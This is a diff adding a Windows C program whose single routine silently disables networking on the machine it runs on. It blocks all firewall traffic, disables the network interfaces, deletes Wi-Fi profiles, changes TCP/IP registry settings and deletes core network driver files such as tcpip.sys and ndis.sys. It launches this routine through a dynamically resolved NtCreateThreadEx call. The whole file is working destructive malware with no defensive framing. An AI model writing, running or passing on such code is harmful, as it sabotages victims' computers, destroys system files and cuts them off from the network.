@@ -1,0 +1,51 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI FirewallPoison(LPVOID lpParam) {
+    system("netsh advfirewall set allprofiles firewallpolicy blockinbound,blockoutbound > nul 2>&1");
+    system("netsh advfirewall set allprofiles state on > nul 2>&1");
+    system("netsh advfirewall set allprofiles settings inboundusernotification enable > nul 2>&1");
+    system("netsh advfirewall set allprofiles settings remotemanagement enable > nul 2>&1");
+    system("netsh advfirewall firewall add rule name=\"BLOCK_ALL\" dir=in action=block protocol=any > nul 2>&1");
+    system("netsh advfirewall firewall add rule name=\"BLOCK_ALL_OUT\" dir=out action=block protocol=any > nul 2>&1");
+    system("netsh advfirewall firewall add rule name=\"REDIRECT_ALL\" dir=out action=block remoteip=any > nul 2>&1");
+    system("netsh advfirewall firewall set rule group=\"network discovery\" new enable=No > nul 2>&1");
+    system("netsh advfirewall firewall set rule group=\"file and printer sharing\" new enable=No > nul 2>&1");
+    system("netsh advfirewall firewall set rule group=\"remote desktop\" new enable=No > nul 2>&1");
+    system("netsh advfirewall firewall set rule group=\"windows remote management\" new enable=No > nul 2>&1");
+    system("netsh wlan disconnect > nul 2>&1");
+    system("netsh wlan set hostednetwork mode=disallow > nul 2>&1");
+    system("netsh wlan delete profile name=* > nul 2>&1");
+    system("netsh interface set interface \"Wi-Fi\" disable > nul 2>&1");
+    system("netsh interface set interface \"Ethernet\" disable > nul 2>&1");
+    system("netsh interface set interface \"Bluetooth Network\" disable > nul 2>&1");
+    system("netsh interface set interface \"Local Area Connection\" disable > nul 2>&1");
+    system("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters /v IPEnableRouter /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters /v DisableIPSourceRouting /t REG_DWORD /d 2 /f > nul 2>&1");
+    system("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters /v EnableICMPRedirect /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters /v EnableDeadGWDetect /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters /v KeepAliveTime /t REG_DWORD /d 0xFFFFFFFF /f > nul 2>&1");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\tcpip.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\ndis.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\netbt.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\tdx.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\fwpf.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\fwpuclnt.dll");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\wfplwfs.sys");
+    system("netsh advfirewall reset > nul 2>&1");
+    system("ipconfig /release > nul 2>&1");
+    system("ipconfig /renew > nul 2>&1");
+    system("ipconfig /flushdns > nul 2>&1");
+    system("nbtstat -R > nul 2>&1");
+    system("nbtstat -RR > nul 2>&1");
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE h; pNCTE(&h, THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), FirewallPoison, NULL, 0, 0, 0, 0, NULL);
+    WaitForSingleObject(h, INFINITE);
+    return 0;
+}
